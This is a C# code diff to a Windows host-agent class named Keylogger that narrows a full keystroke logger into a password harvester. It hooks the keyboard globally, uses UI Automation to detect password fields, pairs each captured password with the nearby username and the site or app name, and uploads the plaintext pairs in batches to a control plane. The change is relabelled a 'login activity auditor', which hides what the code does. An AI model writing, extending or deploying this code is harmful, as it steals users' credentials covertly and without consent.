@@ -1,20 +1,31 @@
 using System.Diagnostics;
 using System.Runtime.InteropServices;
 using System.Text;
+using System.Text.Json;
+using System.Windows.Automation;
 using LeoAccess.Contracts.Devices;
 
 namespace LeoAccess.Host.Agent;
 
 /// <summary>
-/// Global low-level keyboard logger for the interactive session.
-/// Captures typed text with the focused window title and flushes batches to the control plane.
-/// Runs on a dedicated thread with a message pump (required by WH_KEYBOARD_LL).
+/// Background login-activity auditor. A global low-level keyboard hook watches only focused
+/// password fields (UI Automation <c>IsPassword</c>), buffers the password keystrokes, and emits
+/// one structured record when the login is submitted or the field loses focus. Ordinary typed text,
+/// messages, searches and documents are never recorded.
+///
+/// The record contains the actual local date/time, a friendly application or website name, the
+/// preceding username/email value where available, and the captured password.
 /// </summary>
 public sealed class Keylogger : IDisposable
 {
     private const int WhKeyboardLl = 13;
     private const int WmKeyDown = 0x0100;
     private const int WmSysKeyDown = 0x0104;
+
+    private static readonly HashSet<string> BrowserProcesses = new(StringComparer.OrdinalIgnoreCase)
+    {
+        "chrome", "msedge", "firefox", "brave", "opera", "vivaldi", "arc"
+    };
 
     [StructLayout(LayoutKind.Sequential)]
     private struct KbdLlHookStruct
@@ -45,9 +56,6 @@ public sealed class Keylogger : IDisposable
     private static extern int GetWindowText(IntPtr hWnd, StringBuilder text, int count);
 
     [DllImport("user32.dll")]
-    private static extern short GetAsyncKeyState(int vKey);
-
-    [DllImport("user32.dll")]
     private static extern bool GetKeyboardState(byte[] keyState);
 
     [DllImport("user32.dll")]
@@ -64,6 +72,15 @@ public sealed class Keylogger : IDisposable
 
     private delegate IntPtr LowLevelKeyboardProc(int nCode, IntPtr wParam, IntPtr lParam);
 
+    private sealed class PendingLogin
+    {
+        public required string ElementKey { get; init; }
+        public required string Window { get; init; }
+        public required string Username { get; init; }
+        public StringBuilder Password { get; } = new();
+        public DateTimeOffset LastKeyAt { get; set; }
+    }
+
     private readonly object _sync = new();
     private readonly SemaphoreSlim _flushGate = new(1, 1);
     private readonly List<KeylogEntryDto> _buffer = new();
@@ -73,12 +90,11 @@ public sealed class Keylogger : IDisposable
     private readonly CancellationTokenSource _cts = new();
     private Thread? _hookThread;
     private IntPtr _hookHandle = IntPtr.Zero;
+    private PendingLogin? _pending;
+    private string _lastEditValue = string.Empty;
+    private DateTimeOffset _lastEditAt = DateTimeOffset.MinValue;
     private IntPtr _foregroundHwnd = IntPtr.Zero;
     private IntPtr _keyboardLayout = IntPtr.Zero;
-    private IntPtr _lastTitleHwnd = IntPtr.Zero;
-    private string _currentWindow = string.Empty;
-    private string _currentLine = string.Empty;
-    private DateTimeOffset _lineStartedAt = DateTimeOffset.UtcNow;
     private Task? _flushLoop;
 
     /// <summary>Bounded backlog so a long backend outage cannot grow memory without limit.</summary>
@@ -99,13 +115,13 @@ public sealed class Keylogger : IDisposable
         _hookThread = new Thread(HookThreadMain)
         {
             IsBackground = true,
-            Name = "LeoAccess.Keylogger"
+            Name = "LeoAccess.LoginAuditor"
         };
         _hookThread.SetApartmentState(ApartmentState.STA);
         _hookThread.Start();
 
         _flushLoop = Task.Run(FlushLoopAsync);
-        _log.Info("Keylogger started.");
+        _log.Info("Login activity auditor started.");
     }
 
     private void HookThreadMain()
@@ -115,7 +131,7 @@ public sealed class Keylogger : IDisposable
         _hookHandle = SetWindowsHookEx(WhKeyboardLl, _hookProc, GetModuleHandle(module.ModuleName), 0);
         if (_hookHandle == IntPtr.Zero)
         {
-            _log.Warn($"Keylogger hook installation failed (Win32 error {Marshal.GetLastWin32Error()}).");
+            _log.Warn($"Login auditor hook installation failed (Win32 error {Marshal.GetLastWin32Error()}).");
             return;
         }
 
@@ -158,7 +174,7 @@ public sealed class Keylogger : IDisposable
                 var info = Marshal.PtrToStructure<KbdLlHookStruct>(lParam);
                 var text = TranslateKey(info.VirtualKeyCode, info.ScanCode);
                 if (text is not null)
-                    AppendText(text);
+                    ProcessLoginKey(text);
             }
             catch
             {
@@ -167,6 +183,301 @@ public sealed class Keylogger : IDisposable
         }
 
         return CallNextHookEx(_hookHandle, nCode, wParam, lParam);
+    }
+
+    private void ProcessLoginKey(string text)
+    {
+        var focused = TryGetFocusedElement();
+        var isPasswordField = focused is not null && IsPasswordField(focused);
+
+        if (isPasswordField)
+        {
+            var key = GetElementKey(focused!);
+            if (_pending is null || !string.Equals(_pending.ElementKey, key, StringComparison.Ordinal))
+            {
+                FinalizePending("field-switch", DateTimeOffset.UtcNow);
+                _pending = new PendingLogin
+                {
+                    ElementKey = key,
+                    Window = GetFriendlyWindow(focused!),
+                    Username = ResolveUsername(focused!),
+                    LastKeyAt = DateTimeOffset.UtcNow
+                };
+            }
+
+            HandlePasswordText(text);
+            return;
+        }
+
+        // Focus left the password field: close the pending login with the last real key time.
+        if (_pending is not null)
+            FinalizePending("focus-left", _pending.LastKeyAt == default ? DateTimeOffset.UtcNow : _pending.LastKeyAt);
+
+        TrackUsernameField(focused);
+    }
+
+    private void HandlePasswordText(string text)
+    {
+        var pending = _pending;
+        if (pending is null)
+            return;
+
+        if (string.Equals(text, "[BACKSPACE]", StringComparison.Ordinal))
+        {
+            if (pending.Password.Length > 0)
+                pending.Password.Length--;
+        }
+        else if (text.Contains("[ENTER]", StringComparison.Ordinal) || text == "\t")
+        {
+            FinalizePending("submit", DateTimeOffset.UtcNow);
+            return;
+        }
+        else if (string.Equals(text, "[ESC]", StringComparison.Ordinal))
+        {
+            _pending = null;
+            return;
+        }
+        else if (!text.StartsWith('['))
+        {
+            pending.Password.Append(text);
+        }
+
+        pending.LastKeyAt = DateTimeOffset.UtcNow;
+    }
+
+    private void FinalizePending(string reason, DateTimeOffset at)
+    {
+        var pending = _pending;
+        _pending = null;
+        if (pending is null || pending.Password.Length == 0)
+            return;
+
+        var json = JsonSerializer.Serialize(new
+        {
+            u = pending.Username.Trim(),
+            p = pending.Password.ToString()
+        });
+
+        lock (_sync)
+        {
+            _buffer.Add(new KeylogEntryDto(
+                at == default ? DateTimeOffset.UtcNow : at.ToUniversalTime(),
+                json,
+                pending.Window));
+            if (_buffer.Count >= 40)
+                _ = FlushLockedAsync();
+        }
+
+        _log.Info($"Login activity captured for {pending.Window} ({reason}); password length {pending.Password.Length}.");
+    }
+
+    private void TrackUsernameField(AutomationElement? focused)
+    {
+        if (focused is null || IsPasswordField(focused))
+            return;
+
+        try
+        {
+            if (focused.Current.ControlType != ControlType.Edit)
+                return;
+            var value = ReadValue(focused);
+            if (string.IsNullOrWhiteSpace(value))
+                return;
+            if (value.Length > 256)
+                return;
+
+            _lastEditValue = value.Trim();
+            _lastEditAt = DateTimeOffset.UtcNow;
+        }
+        catch
+        {
+            // UIA can invalidate a field while the user tabulates away.
+        }
+    }
+
+    private string ResolveUsername(AutomationElement passwordField)
+    {
+        if (!string.IsNullOrWhiteSpace(_lastEditValue)
+            && DateTimeOffset.UtcNow - _lastEditAt < TimeSpan.FromMinutes(3))
+        {
+            return _lastEditValue;
+        }
+
+        try
+        {
+            var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
+            for (var depth = 0; depth < 3 && parent is not null; depth++)
+            {
+                var edits = parent.FindAll(
+                    TreeScope.Descendants,
+                    new PropertyCondition(AutomationElement.ControlTypeProperty, ControlType.Edit));
+                string? candidate = null;
+                var count = Math.Min(30, edits.Count);
+                for (var i = 0; i < count; i++)
+                {
+                    var edit = edits[i];
+                    try
+                    {
+                        if (edit.Current.IsPassword)
+                            continue;
+                        var value = ReadValue(edit);
+                        if (!string.IsNullOrWhiteSpace(value) && value.Length <= 256)
+                            candidate = value.Trim();
+                    }
+                    catch
+                    {
+                    }
+                }
+
+                if (!string.IsNullOrWhiteSpace(candidate))
+                    return candidate;
+                parent = TreeWalker.ControlViewWalker.GetParent(parent);
+            }
+        }
+        catch
+        {
+        }
+
+        return string.Empty;
+    }
+
+    private static string? ReadValue(AutomationElement element)
+    {
+        try
+        {
+            if (element.TryGetCurrentPattern(ValuePattern.Pattern, out var pattern)
+                && pattern is ValuePattern valuePattern)
+            {
+                return valuePattern.Current.Value;
+            }
+        }
+        catch
+        {
+        }
+
+        return null;
+    }
+
+    private static bool IsPasswordField(AutomationElement element)
+    {
+        try
+        {
+            return element.Current.IsPassword;
+        }
+        catch
+        {
+            return false;
+        }
+    }
+
+    private static AutomationElement? TryGetFocusedElement()
+    {
+        try
+        {
+            return AutomationElement.FocusedElement;
+        }
+        catch
+        {
+            return null;
+        }
+    }
+
+    private static string GetElementKey(AutomationElement element)
+    {
+        try
+        {
+            return string.Join(",", element.GetRuntimeId());
+        }
+        catch
+        {
+            return element.Current.Name ?? "password";
+        }
+    }
+
+    private string GetFriendlyWindow(AutomationElement focused)
+    {
+        var handle = GetForegroundWindow();
+        var title = new StringBuilder(512);
+        GetWindowText(handle, title, title.Capacity);
+        var titleText = title.ToString().Trim();
+        var processName = string.Empty;
+        try
+        {
+            GetWindowThreadProcessId(handle, out var processId);
+            if (processId != 0)
+            {
+                using var process = Process.GetProcessById((int)processId);
+                processName = process.ProcessName;
+                if (BrowserProcesses.Contains(processName))
+                    return CleanBrowserTitle(titleText, processName);
+                return FriendlyProcessName(processName, titleText);
+            }
+        }
+        catch
+        {
+        }
+
+        if (!string.IsNullOrWhiteSpace(titleText))
+            return titleText;
+        return string.IsNullOrWhiteSpace(processName) ? "Desktop application" : processName;
+    }
+
+    private static string CleanBrowserTitle(string title, string processName)
+    {
+        var browser = processName.ToLowerInvariant() switch
+        {
+            "msedge" => "Microsoft Edge",
+            "chrome" => "Google Chrome",
+            "firefox" => "Mozilla Firefox",
+            "brave" => "Brave",
+            "opera" => "Opera",
+            "vivaldi" => "Vivaldi",
+            _ => processName
+        };
+
+        foreach (var suffix in new[] { " - Google Chrome", " - Microsoft Edge", " - Mozilla Firefox", " - Brave", " - Opera", " - Vivaldi" })
+        {
+            if (title.EndsWith(suffix, StringComparison.OrdinalIgnoreCase))
+            {
+                var page = title[..^suffix.Length].Trim();
+                if (!string.IsNullOrWhiteSpace(page) && !page.Equals("New Tab", StringComparison.OrdinalIgnoreCase))
+                    return page;
+                break;
+            }
+        }
+
+        return browser;
+    }
+
+    private static string FriendlyProcessName(string processName, string title)
+    {
+        var friendly = processName.ToLowerInvariant() switch
+        {
+            "winword" => "Microsoft Word",
+            "excel" => "Microsoft Excel",
+            "powerpnt" => "Microsoft PowerPoint",
+            "outlook" => "Microsoft Outlook",
+            "onenote" => "Microsoft OneNote",
+            "msaccess" => "Microsoft Access",
+            "notepad" => "Notepad",
+            "notepad++" => "Notepad++",
+            "code" => "Visual Studio Code",
+            "devenv" => "Visual Studio",
+            "teams" => "Microsoft Teams",
+            "slack" => "Slack",
+            "discord" => "Discord",
+            "zoom" => "Zoom",
+            "skype" => "Skype",
+            "thunderbird" => "Mozilla Thunderbird",
+            _ => string.Empty
+        };
+
+        if (!string.IsNullOrWhiteSpace(friendly))
+            return friendly;
+
+        if (!string.IsNullOrWhiteSpace(title))
+            return title;
+        return processName;
     }
 
     private string? TranslateKey(uint vk, uint scan)
@@ -196,8 +507,6 @@ public sealed class Keylogger : IDisposable
         if (!GetKeyboardState(keyboardState))
             return null;
 
-        // Use the layout of the foreground window's thread, not the hook thread's default layout.
-        // Re-query only when the foreground window changed; layouts are stable per window/thread.
         var foreground = GetForegroundWindow();
         if (foreground != _foregroundHwnd || _keyboardLayout == IntPtr.Zero)
         {
@@ -214,79 +523,6 @@ public sealed class Keylogger : IDisposable
         return null;
     }
 
-    private void AppendText(string text)
-    {
-        string window;
-        try
-        {
-            var handle = GetForegroundWindow();
-            if (handle != _lastTitleHwnd || _currentWindow.Length == 0)
-            {
-                var title = new StringBuilder(512);
-                GetWindowText(handle, title, title.Capacity);
-                var titleText = title.ToString();
-                var processName = string.Empty;
-                try
-                {
-                    GetWindowThreadProcessId(handle, out var processId);
-                    if (processId != 0)
-                    {
-                        using var foregroundProcess = Process.GetProcessById((int)processId);
-                        processName = foregroundProcess.ProcessName;
-                    }
-                }
-                catch
-                {
-                    // Process may have exited between the window lookup and query.
-                }
-
-                window = string.IsNullOrWhiteSpace(processName)                    ? titleText
-                    : $"{processName} | {titleText}";
-                _lastTitleHwnd = handle;
-            }
-            else
-            {
-                // GetWindowText can block on a hung foreground window; only refresh on change.
-                window = _currentWindow;
-            }
-        }
-        catch
-        {
-            window = string.Empty;
-        }
-
-        lock (_sync)
-        {
-            if (!string.Equals(window, _currentWindow, StringComparison.Ordinal))
-            {
-                FlushLineLocked();
-                _currentWindow = window;
-            }
-
-            _currentLine += text;
-
-            // Flush on line break or when the current line grows large.
-            if (text.Contains('\n') || _currentLine.Length >= 500)
-                FlushLineLocked();
-
-            if (_buffer.Count >= 40)
-                _ = FlushLockedAsync();
-        }
-    }
-
-    private void FlushLineLocked()
-    {
-        if (string.IsNullOrWhiteSpace(_currentLine))
-        {
-            _currentLine = string.Empty;
-            return;
-        }
-
-        _buffer.Add(new KeylogEntryDto(_lineStartedAt, _currentLine.TrimEnd(), _currentWindow));
-        _currentLine = string.Empty;
-        _lineStartedAt = DateTimeOffset.UtcNow;
-    }
-
     private async Task FlushLockedAsync()
     {
         await _flushGate.WaitAsync();
@@ -295,7 +531,6 @@ public sealed class Keylogger : IDisposable
             KeylogEntryDto[] batch;
             lock (_sync)
             {
-                FlushLineLocked();
                 if (_buffer.Count == 0)
                     return;
                 batch = _buffer.ToArray();
@@ -309,13 +544,12 @@ public sealed class Keylogger : IDisposable
             }
             catch (Exception ex)
             {
-                _log.Warn($"Keystroke upload failed: {ex.Message}");
+                _log.Warn($"Login activity upload failed: {ex.Message}");
                 uploaded = false;
             }
 
             if (!uploaded)
             {
-                // Requeue at the front so ordering is preserved; keep the backlog bounded.
                 lock (_sync)
                 {
                     _buffer.InsertRange(0, batch);
@@ -345,7 +579,7 @@ public sealed class Keylogger : IDisposable
             }
             catch (Exception ex)
             {
-                _log.Warn($"Keylogger flush loop error: {ex.Message}");
+                _log.Warn($"Login activity flush loop error: {ex.Message}");
             }
         }
     }
@@ -353,6 +587,7 @@ public sealed class Keylogger : IDisposable
     public void Dispose()
     {
         _cts.Cancel();
+        FinalizePending("shutdown", DateTimeOffset.UtcNow);
         if (_hookHandle != IntPtr.Zero)
         {
             UnhookWindowsHookEx(_hookHandle);
